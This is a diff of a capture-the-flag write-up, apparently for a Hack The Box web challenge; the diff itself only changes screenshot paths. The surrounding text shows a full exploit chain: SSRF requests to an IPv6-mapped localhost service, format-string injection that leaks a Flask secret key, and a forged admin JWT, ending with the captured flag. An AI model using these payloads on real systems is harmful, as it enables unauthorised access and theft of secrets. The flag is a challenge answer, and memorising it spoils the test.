@@ -249,11 +249,11 @@ logify.__globals__[app].secret_key
 
 **Double URL encoding.** PHP decodes once to build `$_GET`, and Flask decodes once from `QUERY_STRING`. Same number of decodes, so both sides end up with the *identical* string and `%257B` becomes `%7B` everywhere - the brace never becomes literal for `.format()`.
 
-![Screenshot 2026-11-22 at 23.47.56.png](Screenshot_2026-11-22_at_23.47.56.png)
+![Screenshot 2026-11-22 at 23.47.56.png](/assets/img/htb-offlinea/Screenshot_2026-11-22_at_23.47.56.png)
 
 **HTML entity encoding.** `preg_match()` runs on a raw PHP string. Nothing in the chain HTML-decodes it — not PHP, not `urlparse`, not `str.format()` — so `&#123;` stays five literal characters all the way into the database.
 
-![Screenshot 2026-11-22 at 23.50.43.png](Screenshot_2026-11-22_at_23.50.43.png)
+![Screenshot 2026-11-22 at 23.50.43.png](/assets/img/htb-offlinea/Screenshot_2026-11-22_at_23.50.43.png)
 
 **Single URL encoding on its own.** `%7B` in the query string is decoded by `parse_str()` too, so `$_GET['url']` contains a literal brace and the regex catches it:
 
@@ -335,25 +335,25 @@ GET /bartender.php?url=http%3a%2f%2f%5b%3a%3affff%3a7f00%3a1%5d%3a5000%2flogs%3f
 
 Request 2 (same URL) renders the row planted by request 1:
 
-![Screenshot 2026-11-23 at 02.44.30.png](Screenshot_2026-11-23_at_02.44.30.png)
+![Screenshot 2026-11-23 at 02.44.30.png](/assets/img/htb-offlinea/Screenshot_2026-11-23_at_02.44.30.png)
 
 ```
 GET /pdfs/results-1795376628.pdf
 ```
 
-![Screenshot 2026-11-23 at 02.46.58.png](Screenshot_2026-11-23_at_02.46.58.png)
+![Screenshot 2026-11-23 at 02.46.58.png](/assets/img/htb-offlinea/Screenshot_2026-11-23_at_02.46.58.png)
 
 ```
 GET /bartender.php?url=http%3a%2f%2f%5b%3a%3affff%3a7f00%3a1%5d%3a5000%2flogs%3fssti%3d%7blogify.__globals__%5bapp%5d%7d&url=http%3A%2F%2Fexample.com&name=test&secret=test
 ```
 
-![Screenshot 2026-11-23 at 02.52.30.png](Screenshot_2026-11-23_at_02.52.30.png)
+![Screenshot 2026-11-23 at 02.52.30.png](/assets/img/htb-offlinea/Screenshot_2026-11-23_at_02.52.30.png)
 
 ```
 GET /bartender.php?url=http%3a%2f%2f%5b%3a%3affff%3a7f00%3a1%5d%3a5000%2flogs%3fssti%3d%7blogify.__globals__%5bapp%5d.secret_key%7d&url=http%3A%2F%2Fexample.com&name=test&secret=test
 ```
 
-![Screenshot 2026-11-23 at 03.03.27.png](Screenshot_2026-11-23_at_03.03.27.png)
+![Screenshot 2026-11-23 at 03.03.27.png](/assets/img/htb-offlinea/Screenshot_2026-11-23_at_03.03.27.png)
 
 `secret_key = '676e995249f06f9cbbaae4396a2ba7ba438fe784f44187265377abe958d61dc8'`
 
@@ -390,6 +390,6 @@ print(jwt.encode({"username":"bartender","is_admin":True},"676e995249f06f9cbbaae
 GET /bartender.php?url=http%3a%2f%2f%5b%3a%3affff%3a7f00%3a1%5d%3a5000%2fbartender%3ftoken%3deyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJ1c2VybmFtZSI6ImJhcnRlbmRlciIsImlzX2FkbWluIjp0cnVlfQ.tzNeBmWp6wdWVszYCDPZQuFucA4xblkn5seEV50qxlM&url=http%3A%2F%2Fexample.com&name=test&secret=test
 ```
 
-![image.png](image.png)
+![image.png](/assets/img/htb-offlinea/image.png)
 
 `flag: HTB{4d3083bb8fd3e7b7aa6633a6fe9cdca5}`
